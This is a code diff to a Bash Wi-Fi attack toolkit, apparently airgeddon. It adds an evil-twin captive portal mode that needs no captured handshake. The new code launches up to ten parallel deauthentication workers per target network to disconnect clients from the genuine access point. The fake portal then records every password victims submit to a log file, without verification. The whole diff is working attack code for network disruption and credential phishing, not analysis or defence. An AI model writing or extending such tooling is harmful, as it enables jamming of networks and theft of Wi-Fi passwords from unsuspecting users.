@@ -320,6 +320,8 @@ et_processesfile="ag.et_processes.txt"
 deauther_primary_interface=""
 deauther_secondary_interface=""
 deauther_stopfile=""
+deauther_instance_count=1
+et_portal_without_handshake=0
 secondary_bssid=""
 secondary_essid=""
 secondary_channel=""
@@ -1618,6 +1620,7 @@ function prepare_et_monitor() {
 function prepare_et_interface() {
 
 	debug_print
+	local original_et_interface="${interface}"
 
 	et_initial_state=${ifacemode}
 
@@ -1648,6 +1651,15 @@ function prepare_et_interface() {
 			else
 				ifacemode="Managed"
 			fi
+		fi
+	fi
+
+	if [ "${et_portal_without_handshake:-0}" -eq 1 ]; then
+		if [ "${deauther_primary_interface}" = "${original_et_interface}" ]; then
+			deauther_primary_interface="${interface}"
+		fi
+		if [ "${deauther_secondary_interface}" = "${original_et_interface}" ]; then
+			deauther_secondary_interface="${interface}"
 		fi
 	fi
 }
@@ -3118,6 +3130,44 @@ function select_deauther_interfaces() {
 	fi
 
 	return 0
+}
+
+#Ask how many Deauther workers to start for each selected network
+function ask_deauther_instance_count() {
+
+	debug_print
+	local selected_count
+	while true; do
+		language_strings "${language}" 816 "green"
+		if ! read -rp "> " selected_count; then
+			return 1
+		fi
+		selected_count=${selected_count:-3}
+		if [[ ${selected_count} =~ ^([1-9]|10)$ ]]; then
+			deauther_instance_count=${selected_count}
+			return 0
+		fi
+		language_strings "${language}" 72 "red"
+	done
+}
+
+#Create one supervised group of Deauther workers for a selected network
+function set_deauther_worker_script() {
+
+	debug_print
+	local worker_script="${tmpdir}deauther_workers_${3}.sh"
+	#The generated script expands stopfile when its workers run.
+	#shellcheck disable=SC2016
+	{
+		printf '#!/usr/bin/env bash\n'
+		printf 'stopfile=%q\n' "${deauther_stopfile}"
+		printf 'trap '\'' : > "${stopfile}"; wait; exit 0 '\'' INT TERM\n'
+		printf 'for ((worker=0; worker<%d; worker++)); do\n' "${deauther_instance_count}"
+		#Reset SIGINT before Bash starts Deauther, even if this supervisor inherited it ignored.
+		printf '\tenv --default-signal=INT deauther -bssid %q -i %q -stopfile "${stopfile}" &\n' "${1}" "${2}"
+		printf 'done\nwait\n'
+	} > "${worker_script}"
+	printf -v deauther_worker_cmd 'bash %q' "${worker_script}"
 }
 
 #Interface selection menu
@@ -6201,7 +6251,7 @@ function print_et_target_vars() {
 		fi
 	fi
 
-	if [ "${et_mode}" = "et_captive_portal" ]; then
+	if [ "${et_mode}" = "et_captive_portal" ] && [ "${et_portal_without_handshake:-0}" -eq 0 ]; then
 		if [ -n "${et_handshake}" ]; then
 			language_strings "${language}" 311 "blue"
 		else
@@ -6382,6 +6432,7 @@ function initialize_menu_options_dependencies() {
 	et_sniffing_dependencies=("${optional_tools_names[5]}" "${optional_tools_names[6]}" "${optional_tools_names[7]}" "${optional_tools_names[8]}" "${optional_tools_names[9]}")
 	et_sniffing_sslstrip2_dependencies=("${optional_tools_names[5]}" "${optional_tools_names[6]}" "${optional_tools_names[7]}" "${optional_tools_names[16]}")
 	et_captive_portal_dependencies=("${optional_tools_names[5]}" "${optional_tools_names[6]}" "${optional_tools_names[7]}" "${optional_tools_names[10]}" "${optional_tools_names[11]}")
+	et_unverified_portal_dependencies=("${et_captive_portal_dependencies[@]}" "${optional_tools_names[31]}")
 	deauther_attack_dependencies=("${optional_tools_names[31]}")
 	wash_scan_dependencies=("${optional_tools_names[12]}")
 	reaver_attacks_dependencies=("${optional_tools_names[13]}")
@@ -6520,6 +6571,8 @@ function initialize_menu_and_print_selections() {
 			deauther_primary_interface=""
 			deauther_secondary_interface=""
 			deauther_stopfile=""
+			deauther_instance_count=1
+			et_portal_without_handshake=0
 			et_attack_adapter_prerequisites_ok=0
 			advanced_captive_portal=0
 			print_iface_selected
@@ -6710,6 +6763,7 @@ function clean_tmpfiles() {
 		rm -rf "${tmpdir}${control_et_file}" > /dev/null 2>&1
 		rm -rf "${tmpdir}${control_enterprise_file}" > /dev/null 2>&1
 		rm -rf "${tmpdir}deauther_stop_"* > /dev/null 2>&1
+		rm -f "${tmpdir}deauther_workers_"*.sh > /dev/null 2>&1
 		rm -rf "${tmpdir}parsed_file" > /dev/null 2>&1
 		rm -rf "${tmpdir}${ettercap_file}"* > /dev/null 2>&1
 		rm -rf "${tmpdir}${bettercap_file}"* > /dev/null 2>&1
@@ -7466,6 +7520,7 @@ function evil_twin_attacks_menu() {
 	language_strings "${language}" 396
 	language_strings "${language}" 262 "separator"
 	language_strings "${language}" 263 et_captive_portal_dependencies[@]
+	language_strings "${language}" 815 et_unverified_portal_dependencies[@]
 	print_hint
 
 	read -rp "> " et_option
@@ -7606,7 +7661,7 @@ function evil_twin_attacks_menu() {
 		8)
 			beef_pre_menu
 		;;
-		9)
+		9|10)
 			if contains_element "${et_option}" "${forbidden_options[@]}"; then
 				forbidden_menu_option
 			else
@@ -7628,7 +7683,17 @@ function evil_twin_attacks_menu() {
 						ports_needed["udp"]="${dns_port} ${dhcp_port}"
 						if check_busy_ports; then
 							et_mode="et_captive_portal"
-							et_dos_menu
+							if [ "${et_option}" = "10" ]; then
+								et_portal_without_handshake=1
+								et_dos_attack="Deauther"
+								dos_pursuit_mode=0
+								language_strings "${language}" 817 "yellow"
+								if explore_for_targets_option "WPA3" "" "secondary" && select_deauther_interfaces && ask_deauther_instance_count; then
+									et_prerequisites
+								fi
+							else
+								et_dos_menu
+							fi
 						fi
 					fi
 				else
@@ -10876,6 +10941,12 @@ function exec_et_captive_portal_attack() {
 
 	debug_print
 
+	if [ "${et_portal_without_handshake:-0}" -eq 1 ]; then
+		if ! printf 'Unverified captive portal submissions\nBSSID: %s\nESSID: %s\n\n' "${bssid}" "${essid}" > "${et_captive_portal_logpath}"; then
+			return 1
+		fi
+	fi
+
 	rm -rf "${tmpdir}${webdir}" > /dev/null 2>&1
 	mkdir "${tmpdir}${webdir}" > /dev/null 2>&1
 
@@ -11714,6 +11785,10 @@ function exec_et_deauth() {
 		fi
 
 		deauther_primary_cmd="deauther -bssid ${bssid} -i ${deauther_primary_iface} -stopfile ${deauther_stopfile}"
+		if [ "${et_portal_without_handshake:-0}" -eq 1 ]; then
+			set_deauther_worker_script "${bssid}" "${deauther_primary_iface}" "primary"
+			deauther_primary_cmd="${deauther_worker_cmd}"
+		fi
 		deauther_primary_window_name="Deauther (Primary)"
 		deauther_secondary_window_name="Deauther (Secondary)"
 
@@ -11741,6 +11816,10 @@ function exec_et_deauth() {
 
 		if [ -n "${secondary_bssid}" ]; then
 			deauther_secondary_cmd="deauther -bssid ${secondary_bssid} -i ${deauther_secondary_iface} -stopfile ${deauther_stopfile}"
+			if [ "${et_portal_without_handshake:-0}" -eq 1 ]; then
+				set_deauther_worker_script "${secondary_bssid}" "${deauther_secondary_iface}" "secondary"
+				deauther_secondary_cmd="${deauther_worker_cmd}"
+			fi
 			manage_output "+j -bg \"#000000\" -fg \"#FFC266\" -geometry ${deauther_secondary_window_position} -T \"${deauther_secondary_window_name}\" -xrm \"XTerm*allowTitleOps: false\"" "${deauther_secondary_cmd}" "${deauther_secondary_window_name}"
 			if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "xterm" ]; then
 				et_processes+=($!)
@@ -12742,7 +12821,7 @@ function set_et_control_script() {
 			echo -e "\t${pink_color}${control_msg}${normal_color}\n"
 
 				if [ "\${et_heredoc_mode}" = "et_captive_portal" ]; then
-					if [ -f "${tmpdir}${webdir}${et_successfile}" ]; then
+					if [ "${et_portal_without_handshake:-0}" -eq 0 ] && [ -f "${tmpdir}${webdir}${et_successfile}" ]; then
 						clear
 						echo -e "\t${yellow_color}${et_misc_texts[${language},0]} ${white_color}// ${blue_color}BSSID: ${normal_color}${bssid} ${yellow_color}// ${blue_color}${et_misc_texts[${language},1]}: ${normal_color}\${et_control_window_channel} ${yellow_color}// ${blue_color}ESSID: ${normal_color}${essid}"
 						echo
@@ -13079,6 +13158,8 @@ function prepare_captive_portal_data() {
 function set_captive_portal_page() {
 
 	debug_print
+	local quoted_portal_logpath
+	printf -v quoted_portal_logpath '%q' "${et_captive_portal_logpath}"
 
 	{
 	echo -e "body * {"
@@ -13233,7 +13314,12 @@ function set_captive_portal_page() {
 		if [[ "\${#password}" -ge 8 ]] && [[ "\${#password}" -le 63 ]]; then
 			rm -rf "${tmpdir}${webdir}${currentpassfile}" > /dev/null 2>&1
 			echo "\${password}" > "${tmpdir}${webdir}${currentpassfile}"
-			if aircrack-ng -a 2 -b ${bssid} -w "${tmpdir}${webdir}${currentpassfile}" "${et_handshake}" | grep "KEY FOUND!" > /dev/null; then
+			if [ "${et_portal_without_handshake:-0}" -eq 1 ]; then
+				printf '%s\\n' "\${password}" >> "${tmpdir}${webdir}${attemptsfile}"
+				printf 'Unverified submission: %s\\n' "\${password}" >> ${quoted_portal_logpath}
+				echo 'Submission recorded. Its validity has not been checked.'
+				et_successful=1
+			elif aircrack-ng -a 2 -b ${bssid} -w "${tmpdir}${webdir}${currentpassfile}" "${et_handshake}" | grep "KEY FOUND!" > /dev/null; then
 				touch "${tmpdir}${webdir}${et_successfile}" > /dev/null 2>&1
 				echo '${et_misc_texts[${captive_portal_language},18]}'
 				et_successful=1
@@ -13825,6 +13911,12 @@ function kill_pid_and_children_recursive() {
 			kill -SIGINT "${parent_pid}" &> /dev/null
 		fi
 		while kill -0 "${parent_pid}" 2> /dev/null; do
+			#An exited child may remain a zombie until its supervisor reaps it.
+			local process_state
+			process_state=$(ps -p "${parent_pid}" -o stat= 2> /dev/null)
+			if [[ -z "${process_state}" ]] || [[ "${process_state}" = Z* ]]; then
+				break
+			fi
 			sleep 0.2
 		done
 		return
@@ -13841,7 +13933,7 @@ function kill_pid_and_children_recursive() {
 
 	kill "${parent_pid}" &> /dev/null
 	wait "${parent_pid}" 2> /dev/null
-	}
+}
 
 #Gracefully stop deauther processes on exit/interrupt
 function stop_deauther_on_exit() {
@@ -13890,6 +13982,9 @@ function kill_wpa3_downgrade_attack_processes() {
 function kill_et_windows() {
 
 	debug_print
+
+	#Notify all Deauther workers before traversing or closing their supervisors.
+	stop_deauther_on_exit
 
 	if [ "${dos_pursuit_mode}" -eq 1 ]; then
 		kill_dos_pursuit_mode_processes
@@ -16250,7 +16345,7 @@ function et_prerequisites() {
 		fi
 	fi
 
-	if [ "${et_mode}" = "et_captive_portal" ]; then
+	if [ "${et_mode}" = "et_captive_portal" ] && [ "${et_portal_without_handshake:-0}" -eq 0 ]; then
 
 		language_strings "${language}" 315 "yellow"
 		echo
